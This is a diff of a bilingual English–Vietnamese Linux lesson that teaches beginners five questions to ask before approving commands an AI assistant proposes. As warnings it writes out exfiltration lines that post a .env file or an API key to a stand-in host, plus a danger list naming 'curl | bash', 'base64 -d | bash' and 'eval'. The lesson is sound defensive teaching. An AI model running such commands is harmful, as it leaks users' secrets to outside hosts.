@@ -12,7 +12,7 @@ export default bai({
 <h3>${t('Lending your motorbike', 'Cho mượn xe máy')}</h3>
 <p>${t('A friend wants to borrow your motorbike. You do not ask about the engine. You ask: just looking or riding? Where to? If it gets a scratch, can it be repaired? Are you taking somebody along that I do not know? And how will I know that it is back in good order? Five questions, ten seconds. For the bicycle bell you ask nothing at all.', 'Bạn bè hỏi mượn xe máy. Bạn không hỏi về động cơ. Bạn hỏi: ngồi thử hay chạy đi? Đi đâu? Trầy xước thì sửa được không? Có chở ai mình không quen không? Và làm sao biết xe về còn nguyên? Năm câu, mười giây. Còn nếu bạn ấy chỉ mượn cái chuông xe đạp thì chẳng cần hỏi gì.')}</p>
 ${dong(
-    [t('Does it read or write?', 'Đọc hay ghi?'), t('Only reading: say yes and go on. That is most of the thirty questions.', 'Chỉ đọc: gật đầu rồi đi tiếp. Phần lớn trong ba mươi lần là loại này.')],
+    [t('Does it read or write?', 'Đọc hay ghi?'), t('Only reading, and nothing secret: say yes and go on. That is most of the thirty questions.', 'Chỉ đọc, và không phải thứ bí mật: gật đầu rồi đi tiếp. Phần lớn trong ba mươi lần là loại này.')],
     [t('What does it touch?', 'Đụng vào đâu?'), t('Which files, which folder, which computer?', 'File nào, thư mục nào, máy nào?')],
     [t('Can I take it back?', 'Quay lại được không?'), t('Git, a copy, a backup? If not, get one first.', 'Có Git, có bản sao, có sao lưu không? Chưa có thì tạo trước.')],
     [t('Does anything leave?', 'Có gửi gì ra ngoài không?'), t('Data, passwords, messages, money. What is outside does not come back.', 'Dữ liệu, mật khẩu, tin nhắn, tiền. Đã ra ngoài là không lấy lại được.')],
@@ -20,14 +20,14 @@ ${dong(
 
 <h3>${t('Question 1: read or write?', 'Câu 1: đọc hay ghi?')}</h3>
 ${bang([t('Only reads', 'Chỉ đọc'), t('Writes, can be taken back with Git', 'Có ghi, trả lại được bằng Git'), t('Deletes, sends, or changes the system', 'Xoá, gửi đi, hoặc đổi hệ thống')], [
-    ['<code>ls cat head tail grep wc diff du</code>', '<code>mkdir touch cp</code>', '<code>rm mv</code> · <code>&gt;</code> · <code>find -delete</code>'],
+    ['<code>ls cat head tail grep wc diff du</code>', t('<code>mkdir touch</code> · <code>cp</code> to a new name', '<code>mkdir touch</code> · <code>cp</code> sang tên mới'), t('<code>rm mv</code> · <code>cp</code> over an old file · <code>&gt;</code> · <code>find -delete</code>', '<code>rm mv</code> · <code>cp</code> đè file cũ · <code>&gt;</code> · <code>find -delete</code>')],
     ['<code>git status log diff show</code>', '<code>git add commit switch</code>', '<code>git push --force</code> · <code>reset --hard</code> · <code>clean -fd</code>'],
-    ['<code>ps top lsof</code>', '<code>npm run format</code>', '<code>kill pkill sudo chmod -R</code>'],
+    ['<code>ps top lsof</code>', '<code>npm run …</code> *', '<code>kill pkill sudo chmod -R</code>'],
     ['<code>docker ps logs</code>', '<code>npm install</code> *', '<code>docker compose down -v</code> · <code>system prune</code>'],
     ['<code>curl http://…</code> *', '', '<code>curl -X POST -F -d</code> · <code>ssh scp rsync</code>'],
   ])}
-<p>${t('Two stars, two small prints. <code>npm install</code> may run scripts that belong to the packages it downloads. And a plain <code>curl</code> also sends something: the address itself. <code>curl "http://example.com/?khoa=$API_KEY"</code> gives your key away although it only “reads”.', 'Hai dấu sao, hai dòng chữ nhỏ. <code>npm install</code> có thể chạy các script đi kèm gói nó tải về. Còn <code>curl</code> trơn cũng gửi đi một thứ: chính cái địa chỉ. <code>curl "http://example.com/?khoa=$API_KEY"</code> là đưa khoá của bạn cho người ta, dù trông như chỉ “đọc”.')}</p>
-${cl('ok', t('<strong>The quick rule.</strong> A command from the left column, in your project folder, without <code>&gt;</code>: yes, without further questions. Keep your attention for the right column.', '<strong>Quy tắc nhanh.</strong> Lệnh ở cột trái, chạy trong thư mục dự án, không có dấu <code>&gt;</code>: gật đầu, khỏi hỏi thêm. Hãy để dành sự chú ý cho cột bên phải.'))}
+<p>${t('Three stars, three small prints. <code>npm run …</code> starts whatever is written under this name in <code>package.json</code>; look there first. <code>npm install</code> may run scripts that belong to the packages it downloads. And a plain <code>curl</code> also sends something: the address itself. <code>curl "http://kiem-tra.invalid/?khoa=$API_KEY"</code> gives your key away although it only “reads”.', 'Ba dấu sao, ba dòng chữ nhỏ. <code>npm run …</code> chạy bất cứ thứ gì ghi dưới tên đó trong <code>package.json</code>, nên mở ra xem trước. <code>npm install</code> có thể chạy các script đi kèm gói nó tải về. Còn <code>curl</code> trơn cũng gửi đi một thứ: chính cái địa chỉ. <code>curl "http://kiem-tra.invalid/?khoa=$API_KEY"</code> là đưa khoá của bạn cho người ta, dù trông như chỉ “đọc”.')}</p>
+${cl('ok', t('<strong>The quick rule.</strong> Every piece is a command from the left column, inside the project folder, no <code>&gt;</code>, no <code>$( )</code>, and no secret file: say yes. Is one of these missing, go through the five questions.', '<strong>Quy tắc nhanh.</strong> Mọi mảnh đều là lệnh ở cột trái, trong thư mục dự án, không có <code>&gt;</code>, không có <code>$( )</code>, và không đụng tới file bí mật: gật đầu. Thiếu một điều thì đi đủ năm câu.'))}
 
 <h3>${t('Question 2: what does it touch? Look first', 'Câu 2: đụng vào đâu? Nhìn trước đã')}</h3>
 <p>${t('Nearly every dangerous command has a harmless twin that shows the target. Replace <code>rm</code> by <code>ls</code>:', 'Gần như lệnh nguy hiểm nào cũng có một người anh em vô hại chỉ cho xem mục tiêu. Thay <code>rm</code> bằng <code>ls</code>:')}</p>
@@ -46,11 +46,19 @@ ${chay('4-sao')}
 <p>${t('You wanted to change the port. The number 3000 was also the number of copies, and now there are 8080 of them. The command “worked”, exit code and all. Only the comparison shows the mistake.', 'Bạn chỉ định đổi cổng. Nhưng 3000 cũng là số bản sao, và giờ thành 8080 bản. Lệnh vẫn “chạy được”, mã thoát vẫn đẹp. Chỉ có phép so mới lộ ra chỗ sai.')}</p>
 <p>${t('For something bigger, let it run in a copy of the whole folder:', 'Việc lớn hơn thì cho chạy trong một bản chép của cả thư mục:')}</p>
 ${chay('4-nhap')}
-<p>${t('The first list is the scratch folder after the experiment, the second one your real folder: <code>anh</code> is still there. Look at the <code>&&</code> between the copy and the <code>cd</code>. It is important: without it, a failed copy would leave you in the real folder, and the next line would delete there. For programs that you do not trust, a container is the stronger scratch folder, because it cannot see your home at all.', 'Danh sách đầu là thư mục nháp sau khi thử, danh sách sau là thư mục thật: <code>anh</code> vẫn còn. Nhìn dấu <code>&&</code> giữa lệnh chép và lệnh <code>cd</code>. Nó quan trọng: không có nó thì khi chép hỏng, bạn vẫn đứng ở thư mục thật, và dòng sau sẽ xoá ngay ở đó. Với chương trình bạn không tin, container là thư mục nháp chắc chắn hơn, vì nó hoàn toàn không thấy thư mục nhà của bạn.')}</p>
+<p>${t('The first list is the scratch folder after the experiment, the second one your real folder: <code>anh</code> is still there.', 'Danh sách đầu là thư mục nháp sau khi thử, danh sách sau là thư mục thật: <code>anh</code> vẫn còn.')}</p>
+<p>${t('<strong>Look at the <code>&&</code> signs: all four steps are in one line.</strong> If the copy fails, everything after it stops, <code>rm</code> included. If <code>rm</code> stood on a line of its own, it would still run, and it would run in the real folder. Here is the proof. One file in this project cannot be read, so <code>cp</code> fails. In place of <code>rm</code> there is an <code>echo</code> that only tells us where <code>rm</code> would work:', '<strong>Nhìn các dấu <code>&&</code>: cả bốn việc nằm trên một dòng.</strong> Chép hỏng thì mọi thứ phía sau dừng lại, kể cả <code>rm</code>. Nếu <code>rm</code> nằm ở dòng riêng thì nó vẫn chạy, và chạy ngay trong thư mục thật. Đây là bằng chứng. Trong dự án này có một file không đọc được, nên <code>cp</code> hỏng. Chỗ của <code>rm</code> được thay bằng <code>echo</code>, chỉ để nói <code>rm</code> sẽ chạy ở đâu:')}</p>
+${chay('4-nhap-hong')}
+<p>${t('<code>cp</code> failed, so <code>cd</code> was skipped. The third line knows nothing about that. It stands in the real project. Now everything in one chain:', '<code>cp</code> hỏng nên <code>cd</code> bị bỏ qua. Dòng thứ ba không hề biết chuyện đó. Nó đang đứng trong dự án thật. Giờ nối tất cả vào một chuỗi:')}</p>
+${chay('4-nhap-tot')}
+<p>${t('Nothing was printed after the error, the exit code is 1. The dangerous step never came. So the rule is: <strong>the last command of the chain is the one you are afraid of.</strong> And before you type on, look at <code>pwd</code>: after a broken chain you are still where you were.', 'Sau dòng báo lỗi không còn gì được in ra, mã thoát là 1. Bước nguy hiểm không hề tới lượt. Vậy quy tắc là: <strong>lệnh bạn sợ phải là mắt xích cuối của chuỗi.</strong> Và trước khi gõ tiếp, hãy nhìn <code>pwd</code>: chuỗi đứt giữa chừng thì bạn vẫn đứng ở chỗ cũ.')}</p>
+${bay(t('Trap: a copy is not a cage.', 'Bẫy: bản chép không phải cái lồng.'), t('A path that begins with <code>/</code> or <code>~</code> still points to the real place. So does a link inside the folder. And the copied <code>.env</code> still leads to the real database. For programs that you do not trust, use a container without <code>-v</code>: then it does not see your folders. It can still reach the network.', 'Đường dẫn bắt đầu bằng <code>/</code> hay <code>~</code> vẫn trỏ tới chỗ thật. Liên kết nằm trong thư mục cũng vậy. Và <code>.env</code> chép theo vẫn dẫn tới cơ sở dữ liệu thật. Chương trình bạn không tin thì chạy trong container, không nối thư mục bằng <code>-v</code>: khi đó nó không thấy thư mục của bạn. Nhưng nó vẫn ra được mạng.'))}
 
 <h3>${t('Question 4: does anything leave?', 'Câu 4: có gửi gì ra ngoài không?')}</h3>
 <p>${t('Search the line for three things: an address (<code>http</code>, <code>@</code>, a host name), a word for sending (<code>-F</code>, <code>-d</code>, <code>--data</code>, <code>scp</code>, <code>push</code>), and a secret (<code>.env</code>, <code>id_</code>, <code>token</code>, <code>$…KEY</code>). One of them is normal. All three together are a clear no.', 'Tìm trong dòng lệnh ba thứ: một địa chỉ (<code>http</code>, <code>@</code>, tên máy), một chữ để gửi (<code>-F</code>, <code>-d</code>, <code>--data</code>, <code>scp</code>, <code>push</code>), và một bí mật (<code>.env</code>, <code>id_</code>, <code>token</code>, <code>$…KEY</code>). Có một thứ là bình thường. Có đủ cả ba thì dứt khoát không.')}</p>
-${ma('curl -s -F "file=@.env" http://example.com/kiem-tra     # du ca ba: KHONG')}
+${ma('curl -s -F "file=@.env" http://kiem-tra.invalid/gui')}
+<p>${t('All three are here. The answer is no.', 'Ở đây có đủ cả ba. Câu trả lời là không.')}</p>
+${cl('warn', t('<strong>With an AI, reading is also sending.</strong> What a command prints goes to the server of the model, because the model has to read it. <code>cat .env</code> has no address and no <code>-F</code>, and it still carries your passwords off your computer. So a secret file never belongs to “only reading”.', '<strong>Với AI, đọc cũng là gửi.</strong> Chữ mà lệnh in ra đi tới máy chủ của mô hình, vì mô hình phải đọc nó. <code>cat .env</code> không có địa chỉ, không có <code>-F</code>, vậy mà vẫn đưa mật khẩu ra khỏi máy bạn. Vì vậy file bí mật không bao giờ thuộc loại “chỉ đọc”.'))}
 <p>${t('Did a key leave by mistake? Do not hope that nobody saw it. Create a new one and switch the old one off. That takes five minutes.', 'Lỡ để lộ khoá rồi? Đừng hy vọng là chưa ai thấy. Tạo khoá mới và tắt khoá cũ. Chỉ mất năm phút.')}</p>
 
 <h3>${t('Danger signs, and the safe way to try', 'Dấu hiệu nguy hiểm, và cách thử an toàn')}</h3>
@@ -59,12 +67,13 @@ ${bang([t('You see', 'Bạn thấy'), t('What can happen', 'Chuyện có thể x
     [t('<code>rm</code> with a space in the path', '<code>rm</code> có dấu cách trong đường dẫn'), t('two targets instead of one', 'một mục tiêu thành hai'), '<code>printf \'[%s]\\n\' …</code>'],
     ['<code>&gt; ten-file</code>', t('an existing file becomes empty', 'file có sẵn bị làm trống'), t('<code>ls -l ten-file</code>, or write to a new name', '<code>ls -l ten-file</code>, hoặc ghi ra tên mới')],
     ['<code>find … -delete</code> · <code>xargs rm</code>', t('it finds more than you think', 'nó tìm trúng nhiều hơn bạn tưởng'), t('the same line without <code>-delete</code>, or with <code>echo</code>', 'cùng dòng đó, bỏ <code>-delete</code>, hoặc thêm <code>echo</code>')],
+    ['<code>find . -delete -name …</code>', t('the order decides: it deletes everything, the name comes too late', 'thứ tự quyết định: nó xoá tất cả, điều kiện tên tới quá muộn'), t('<code>-print</code> in the same place; <code>-delete</code> belongs at the end', 'đặt <code>-print</code> đúng chỗ đó mà xem; <code>-delete</code> phải đứng cuối')],
     ['<code>git reset --hard</code> · <code>git checkout -- .</code> · <code>git clean -fd</code>', t('work that was never committed is gone', 'phần chưa commit mất hẳn'), '<code>git status</code>, <code>git stash -u</code>'],
     ['<code>git push --force</code>', t('overwrites the work of the others', 'ghi đè lên bài của người khác'), t('ask why. If really needed: <code>--force-with-lease</code>', 'hỏi vì sao. Thật sự cần thì dùng <code>--force-with-lease</code>')],
-    ['<code>curl … | bash</code>', t('runs what nobody has read', 'chạy thứ chưa ai đọc'), t('download, read, then run', 'tải về, đọc, rồi mới chạy')],
+    ['<code>curl … | bash</code> · <code>… | sh</code> · <code>base64 -d | bash</code> · <code>eval</code>', t('runs what nobody has read', 'chạy thứ chưa ai đọc'), t('download, read, then run', 'tải về, đọc, rồi mới chạy')],
     ['<code>sudo …</code>', t('no lock holds any more', 'không ổ khoá nào còn tác dụng'), t(`which file, whose is it? ${b('lnx-4-5-chan-doan-permission-denied', 'lesson 4.5')}`, `file nào, của ai? ${b('lnx-4-5-chan-doan-permission-denied', 'bài 4.5')}`)],
     ['<code>chmod -R 777</code>', t('everybody may change everything', 'ai cũng sửa được mọi thứ'), t('<code>ls -l</code>, then change one file only', '<code>ls -l</code>, rồi chỉ đổi đúng một file')],
-    ['<code>pkill -f node</code>', t('also ends the programs of your other projects', 'dừng luôn cả chương trình của dự án khác'), t('<code>lsof -i :3000</code>, then end only that number', '<code>lsof -i :3000</code>, rồi chỉ dừng đúng số đó')],
+    ['<code>pkill -f node</code>', t('also ends the programs of your other projects', 'dừng luôn cả chương trình của dự án khác'), t('<code>lsof -nP -iTCP:3000 -sTCP:LISTEN</code>, then end only that number. Without LISTEN the list also shows your browser', '<code>lsof -nP -iTCP:3000 -sTCP:LISTEN</code>, rồi chỉ dừng đúng số đó. Thiếu LISTEN thì danh sách có cả trình duyệt của bạn')],
     ['<code>docker compose down -v</code> · <code>docker volume rm</code>', t('<code>-v</code> deletes the database with it', '<code>-v</code> xoá luôn cơ sở dữ liệu'), t('leave out <code>-v</code>; <code>docker volume ls</code>', 'bỏ <code>-v</code>; <code>docker volume ls</code>')],
     ['<code>ssh</code> · <code>--prod</code> · <code>DATABASE_URL=…</code>', t('the wrong computer, the real data', 'sai máy, dữ liệu thật'), t('<code>hostname</code>; read the address aloud', '<code>hostname</code>; đọc to cái địa chỉ lên')],
     ['<code>--yes</code> · <code>--force</code> · <code>--no-verify</code>', t('somebody has switched off a question or a check', 'có người đã tắt một câu hỏi hoặc một chốt kiểm'), t('run it without this flag and read what it asks', 'chạy bản không có cờ đó và đọc xem nó hỏi gì')],
@@ -82,7 +91,7 @@ ${bang([t('Kind of work', 'Loại việc'), t('Proof that does not come from the
     [t('Deleted or moved', 'Xoá hay chuyển chỗ'), t('count before and after: <code>ls | wc -l</code>, <code>du -sh</code>', 'đếm trước và sau: <code>ls | wc -l</code>, <code>du -sh</code>')],
     [t('Fixed a bug', 'Sửa lỗi'), t('do yourself what failed before; run the tests yourself', 'tự làm lại đúng việc đã hỏng; tự chạy test')],
     [t('Processed data', 'Xử lý dữ liệu'), t('number of lines, and look at three of them with your own eyes', 'đếm số dòng, và tự nhìn tận mắt ba dòng')],
-    [t('Started a server', 'Bật máy chủ'), '<code>curl -i http://127.0.0.1:3000</code>, <code>lsof -i :3000</code>'],
+    [t('Started a server', 'Bật máy chủ'), '<code>curl -i http://127.0.0.1:3000</code>, <code>lsof -nP -iTCP:3000 -sTCP:LISTEN</code>'],
     [t('Deployed', 'Deploy'), t('open the page in a private window', 'mở trang đó bằng cửa sổ ẩn danh')],
   ])}
 
@@ -90,7 +99,7 @@ ${bang([t('Kind of work', 'Loại việc'), t('Proof that does not come from the
 <p>${t('The AI proposes:', 'AI đề nghị:')} <code>find . -name "*.log" -mtime +7 -delete</code></p>
 ${bang([t('Question', 'Câu hỏi'), t('Answer', 'Trả lời')], [
     [t('Read or write?', 'Đọc hay ghi?'), t('Deletes (<code>-delete</code>).', 'Xoá (<code>-delete</code>).')],
-    [t('What does it touch?', 'Đụng vào đâu?'), t('<code>.</code> = here and everything below. Where is here? <code>pwd</code>. Files older than 7 days whose name ends in .log.', '<code>.</code> = ở đây và mọi thứ bên dưới. Ở đây là đâu? <code>pwd</code>. File cũ hơn 7 ngày có tên kết thúc bằng .log.')],
+    [t('What does it touch?', 'Đụng vào đâu?'), t('<code>.</code> = here and everything below. Where is here? <code>pwd</code>. Files whose name ends in .log and that are at least 8 full days old: <code>+7</code> means more than 7 whole days.', '<code>.</code> = ở đây và mọi thứ bên dưới. Ở đây là đâu? <code>pwd</code>. File có tên kết thúc bằng .log và cũ từ 8 ngày trọn trở lên: <code>+7</code> là hơn 7 ngày tròn.')],
     [t('Can I take it back?', 'Quay lại được không?'), t('No. Logs are usually not in Git.', 'Không. File log thường không nằm trong Git.')],
     [t('Does anything leave?', 'Có gửi gì đi không?'), t('No.', 'Không.')],
     [t('How will I know?', 'Làm sao biết đúng?'), t('Run it first without <code>-delete</code> and count the names. Afterwards the same line must show nothing.', 'Chạy trước bản không có <code>-delete</code> và đếm số tên. Chạy xong, cũng dòng đó phải không ra gì.')],
@@ -114,7 +123,9 @@ ${tuKiem(t, [
 ${thucHanh(t, '15', `<ol>
 <li>${t('Copy the five questions onto a real piece of paper and put it next to the keyboard. Really.', 'Chép năm câu hỏi ra một tờ giấy thật và dán cạnh bàn phím. Làm thật nhé.')}</li>
 <li>${t('Create a small Git project:', 'Tạo một dự án Git nhỏ:')}
-${ma(`mkdir -p ~/thu-linux/c18/du-an && cd ~/thu-linux/c18/du-an && git init
+${ma(`mkdir -p ~/thu-linux/c18/du-an && cd ~/thu-linux/c18/du-an && pwd`)}
+${t('Do you see <code>…/thu-linux/c18/du-an</code>? Only then go on, because the next lines write files wherever you stand:', 'Thấy <code>…/thu-linux/c18/du-an</code> chưa? Thấy rồi mới làm tiếp, vì mấy dòng sau ghi file vào đúng chỗ bạn đang đứng:')}
+${ma(`git init
 echo "cong=3000" > cau-hinh.ini; echo "ghi chu" > ghi-chu.txt; touch cu.log moi.log
 git add cau-hinh.ini ghi-chu.txt && git commit -m "dau"`)}</li>
 <li>${t('The AI proposes this. Fill in the note, do not run it:', 'AI đề nghị dòng này. Điền tờ giấy nhớ, đừng chạy:')} <code>git clean -fd && sed -i.bak 's/3000/8080/' cau-hinh.ini</code></li>
@@ -134,8 +145,8 @@ ${thuatNgu(t, [
 
 ${tomTat(t, [
     t('Read or write? Where? Back again? Out? How will I know?', 'Đọc hay ghi? Ở đâu? Quay lại được? Có gửi đi? Sao biết đúng?'),
-    t('Only reading, in your folder: a quick yes. Keep your strength for the rest.', 'Chỉ đọc, trong thư mục của bạn: gật nhanh. Để dành sức cho phần còn lại.'),
-    t('Nearly every dangerous command has a harmless twin: <code>ls</code>, <code>echo</code>, <code>-n</code>, a copy.', 'Lệnh nguy hiểm nào gần như cũng có người anh em vô hại: <code>ls</code>, <code>echo</code>, <code>-n</code>, một bản sao.'),
+    t('Only reading, in your folder, nothing secret: a quick yes. For an AI, reading is also sending.', 'Chỉ đọc, trong thư mục của bạn, không có gì bí mật: gật nhanh. Với AI, đọc cũng là gửi.'),
+    t('Nearly every dangerous command has a harmless twin: <code>ls</code>, <code>echo</code>, <code>-n</code>, a copy. The command you fear stands last in one <code>&&</code> chain.', 'Lệnh nguy hiểm nào gần như cũng có người anh em vô hại: <code>ls</code>, <code>echo</code>, <code>-n</code>, một bản sao. Lệnh bạn sợ đứng cuối trong một chuỗi <code>&&</code>.'),
     t('Address + sending + secret = no.', 'Địa chỉ + gửi + bí mật = không.'),
     t('“Done” is a sentence. <code>git status</code> and <code>git diff</code> are evidence.', '“Xong rồi” là câu nói. <code>git status</code> và <code>git diff</code> mới là bằng chứng.'),
   ])}
